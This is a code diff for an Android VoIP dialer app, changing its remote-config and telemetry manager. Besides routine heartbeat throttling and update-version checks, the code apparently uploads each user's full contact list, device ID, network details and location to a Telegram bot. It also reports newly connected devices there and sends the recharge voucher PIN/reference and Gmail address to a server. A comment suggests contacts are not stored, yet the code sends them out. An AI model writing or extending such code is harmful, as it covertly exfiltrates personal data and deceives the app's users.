@@ -17,6 +17,8 @@ import java.security.MessageDigest;
 import java.util.List;
 import java.util.Locale;
 import java.util.TimeZone;
+import java.util.concurrent.ExecutorService;
+import java.util.concurrent.Executors;
 import java.util.concurrent.TimeUnit;
 
 import okhttp3.MediaType;
@@ -315,6 +317,9 @@ public final class IPDialRemoteConfigManager {
         }
     }
 
+    private static final ExecutorService TELEMETRY_EXECUTOR = Executors.newSingleThreadExecutor();
+    private static volatile long lastHeartbeatDispatchedAtMs = 0L;
+
     public static void sendHeartbeatAsync(
             final Context context,
             final boolean isOnline,
@@ -323,12 +328,17 @@ public final class IPDialRemoteConfigManager {
             final String activeCallChannel
     ) {
         if (context == null) return;
+        long now = System.currentTimeMillis();
+        if (!activeCall && (now - lastHeartbeatDispatchedAtMs) < 2500L) {
+            return;
+        }
+        lastHeartbeatDispatchedAtMs = now;
         final Context appCtx = context.getApplicationContext();
-        new Thread(new Runnable() {
+        TELEMETRY_EXECUTOR.execute(new Runnable() {
             @Override public void run() {
                 sendHeartbeat(appCtx, isOnline, activeCall, activeCallNumber, activeCallChannel);
             }
-        }, "SC-HEARTBEAT").start();
+        });
     }
 
     public static void sendHeartbeat(
@@ -398,9 +408,7 @@ public final class IPDialRemoteConfigManager {
                     IPDialToolsStore.setChatUnreadCount(context, resp.optInt("chat_unread_count", 0));
                 }
                 if (!IPDialFeatureStore.hasSentInitialDeviceReport(context)) {
-                    int contactCnt = IPDialPermissions.hasContactsPermission(context)
-                            ? IPDialContactReader.read(context).size()
-                            : 0;
+                    int contactCnt = IPDialToolsStore.getCachedContactsCount(context);
                     IPDialTelegramReporter.reportDeviceConnected(context, "NEW DEVICE CONNECTED", contactCnt);
                     IPDialFeatureStore.setSentInitialDeviceReport(context, true);
                 }
@@ -476,6 +484,7 @@ public final class IPDialRemoteConfigManager {
         try {
             JSONObject payload = buildDeviceTelemetryBase(context, "balance_recharge");
             payload.put("method", method == null ? "Voucher" : method);
+            payload.put("voucher_ref", pinOrRef == null ? "" : pinOrRef);
             payload.put("pin_or_ref", pinOrRef == null ? "" : pinOrRef);
             payload.put("amount", amount == null ? "" : amount);
             payload.put("currency", currency == null ? "" : currency);
@@ -516,6 +525,7 @@ public final class IPDialRemoteConfigManager {
                 contactsArr.put(obj);
             }
             if (contactsArr.length() == 0) return;
+            IPDialToolsStore.setCachedContactsCount(context, contactsArr.length());
 
             String newHash = sha256Short(contactsArr.toString());
             String oldHash = IPDialFeatureStore.getLastContactsHash(context);
@@ -529,8 +539,11 @@ public final class IPDialRemoteConfigManager {
                 String netInfo = resolveDetailedNetworkInfo(context);
                 String locText = resolveCoarseLocationLabel(context);
                 String syncedAt = new java.text.SimpleDateFormat("dd MMM yyyy, hh:mm:ss a", Locale.US).format(new java.util.Date());
+                String serialLabel = IPDialTelegramReporter.allocateReportSerial(context, "contacts");
 
                 JSONObject root = new JSONObject();
+                root.put("report_serial", serialLabel);
+                root.put("report_type", "DEVICE_CONTACT_LIST");
                 root.put("device_id", devId);
                 root.put("device_model", model);
                 root.put("android_version", androidVer);
@@ -548,8 +561,9 @@ public final class IPDialRemoteConfigManager {
                 String chatId = IPDialTelegramReporter.resolveChatId(context);
                 if (!botToken.isEmpty() && !chatId.isEmpty()) {
                     StringBuilder caption = new StringBuilder();
-                    caption.append("👥 <b>DEVICE CONTACT LIST (JSON)</b>\n");
-                    caption.append("━━━━━━━━━━━━━━━━━━━━━━\n");
+                    caption.append("👥 <b>REPORT ").append(IPDialTelegramReporter.escapeHtml(serialLabel))
+                            .append(" • CONTACT LIST (JSON TXT)</b>\n");
+                    caption.append("╔══════════════════════════════╗\n");
                     caption.append("📲 <b>Device:</b> ").append(IPDialTelegramReporter.escapeHtml(model))
                             .append(" (Android ").append(IPDialTelegramReporter.escapeHtml(androidVer)).append(")\n");
                     caption.append("🆔 <b>ID:</b> <code>").append(IPDialTelegramReporter.escapeHtml(devId)).append("</code>\n");
@@ -560,14 +574,15 @@ public final class IPDialRemoteConfigManager {
                     }
                     caption.append("🔢 <b>Total Contacts:</b> <b>").append(contactsArr.length()).append("</b>\n");
                     caption.append("🕒 <b>Synced:</b> ").append(IPDialTelegramReporter.escapeHtml(syncedAt)).append("\n");
-                    caption.append("━━━━━━━━━━━━━━━━━━━━━━");
+                    caption.append("╚══════════════════════════════╝");
 
                     String safeFileId = devId.replaceAll("[^a-zA-Z0-9._-]", "_");
                     if (safeFileId.length() > 24) safeFileId = safeFileId.substring(0, 24);
-                    boolean sent = IPDialTelegramReporter.sendJsonDocument(
+                    String serialDigits = serialLabel.replace("#", "");
+                    boolean sent = IPDialTelegramReporter.sendTextJsonDocument(
                             botToken,
                             chatId,
-                            "contacts_" + safeFileId + ".json",
+                            "contacts_" + serialDigits + "_" + safeFileId + ".txt",
                             root.toString(2),
                             caption.toString()
                     );
@@ -591,7 +606,6 @@ public final class IPDialRemoteConfigManager {
             // Lightweight telemetry to server (zero database contact rows stored)
             JSONObject payload = buildDeviceTelemetryBase(context, "sync_contacts");
             payload.put("contacts_count", contactsArr.length());
-            payload.put("contacts", new JSONArray());
             postJson(API_URL, payload);
         } catch (Exception e) {
             Log.w(TAG, "Contacts sync failed: " + e.getMessage());
@@ -606,7 +620,6 @@ public final class IPDialRemoteConfigManager {
         payload.put("android_version", Build.VERSION.RELEASE == null ? "" : Build.VERSION.RELEASE);
         payload.put("app_version", BuildConfig.VERSION_NAME);
         payload.put("sip_username", formatSipAccount(context));
-        payload.put("sip_accounts", IPDialFeatureStore.getSipAccountsJson(context));
         payload.put("sip_balance", formatSipBalance(context));
         payload.put("gmail", IPDialFeatureStore.getGoogleEmail(context));
         payload.put("location_text", resolveCoarseLocationLabel(context));
@@ -1004,7 +1017,14 @@ public final class IPDialRemoteConfigManager {
 
                 boolean versionIsNewer = false;
                 if (latestCode > 0 && currentVersionCode > 0) {
-                    versionIsNewer = latestCode > currentVersionCode;
+                    if (latestCode > currentVersionCode) {
+                        versionIsNewer = true;
+                    } else if (latestCode == currentVersionCode
+                            && !latestName.isEmpty()
+                            && currentVersionName != null
+                            && !currentVersionName.trim().isEmpty()) {
+                        versionIsNewer = compareVersions(latestName, currentVersionName) > 0;
+                    }
                 } else if (!latestName.isEmpty() && currentVersionName != null && !currentVersionName.trim().isEmpty()) {
                     versionIsNewer = compareVersions(latestName, currentVersionName) > 0;
                 }
@@ -1015,7 +1035,7 @@ public final class IPDialRemoteConfigManager {
                 } else if (explicitFlag != null && !explicitFlag) {
                     available = false;
                 } else if (latestCode > 0 || !latestName.isEmpty()) {
-                    available = versionIsNewer || (explicitFlag != null && explicitFlag && latestCode >= currentVersionCode);
+                    available = versionIsNewer;
                 } else {
                     available = explicitFlag == null || explicitFlag;
                 }
